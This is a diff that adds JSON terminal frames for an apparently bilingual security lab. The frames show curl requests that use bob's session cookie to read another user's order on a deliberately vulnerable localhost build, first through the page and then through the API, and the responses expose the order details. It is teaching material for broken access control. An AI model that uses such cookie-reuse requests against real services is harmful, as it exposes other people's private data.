@@ -1,0 +1,112 @@
+{
+ "frames": [
+  {
+   "kind": "terminal",
+   "ep": 5,
+   "station": 5,
+   "beat": {
+    "n": 7,
+    "ar": "الحالة",
+    "en": "state"
+   },
+   "id": "s5b-s5b-b7-1",
+   "kicker": "the same cookie, the page",
+   "lines": [
+    {
+     "t": "curl -s -b 'sid=bob' localhost:4401/orders/1001",
+     "cls": "cmd"
+    }
+   ]
+  },
+  {
+   "kind": "terminal",
+   "ep": 5,
+   "station": 5,
+   "beat": {
+    "n": 7,
+    "ar": "الحالة",
+    "en": "state"
+   },
+   "id": "s5b-s5b-b7-2",
+   "kicker": "the same cookie, the page",
+   "lines": [
+    {
+     "t": "curl -s -b 'sid=bob' localhost:4401/orders/1001",
+     "cls": "cmd"
+    },
+    {
+     "t": "200  Order 1001 - owner user id 1 - tenant 1",
+     "cls": "out"
+    }
+   ]
+  },
+  {
+   "kind": "terminal",
+   "ep": 5,
+   "station": 5,
+   "beat": {
+    "n": 7,
+    "ar": "الحالة",
+    "en": "state"
+   },
+   "id": "s5b-s5b-b7-3",
+   "kicker": "one thing changed: the path",
+   "lines": [
+    {
+     "t": "curl -s -b 'sid=bob' localhost:4401/api/orders/1001",
+     "cls": "cmd"
+    }
+   ]
+  },
+  {
+   "kind": "terminal",
+   "ep": 5,
+   "station": 5,
+   "beat": {
+    "n": 7,
+    "ar": "الحالة",
+    "en": "state"
+   },
+   "id": "s5b-s5b-b7-4",
+   "kicker": "one thing changed: the path",
+   "lines": [
+    {
+     "t": "curl -s -b 'sid=bob' localhost:4401/api/orders/1001",
+     "cls": "cmd"
+    },
+    {
+     "t": "{ \"order\": { \"id\": 1001, \"user_id\": 1, \"tenant_id\": 1, \"total_cents\": 12000,",
+     "cls": "out"
+    },
+    {
+     "t": "  \"address\": \"12 Mill Lane\", \"status\": \"shipped\" }, \"build\": \"vuln\" }",
+     "cls": "out"
+    }
+   ]
+  },
+  {
+   "kind": "terminal",
+   "ep": 5,
+   "station": 5,
+   "beat": {
+    "n": 7,
+    "ar": "الحالة",
+    "en": "state"
+   },
+   "id": "s5b-s5b-b7-5",
+   "kicker": "the api behind the page",
+   "headline": "نفس الكوكي، باب تاني",
+   "lines": [
+    {
+     "t": "curl -s -b 'sid=bob' localhost:4401/api/orders/1001",
+     "cls": "cmd"
+    },
+    {
+     "t": "{ \"order\": { \"id\": 1001, \"user_id\": 1, ... }, \"build\": \"vuln\" }",
+     "cls": "out"
+    }
+   ],
+   "cap": "measured at lab ef76c52: bob's cookie on alice's order answers 200 on both the page and the api in the vulnerable build"
+  }
+ ]
+}
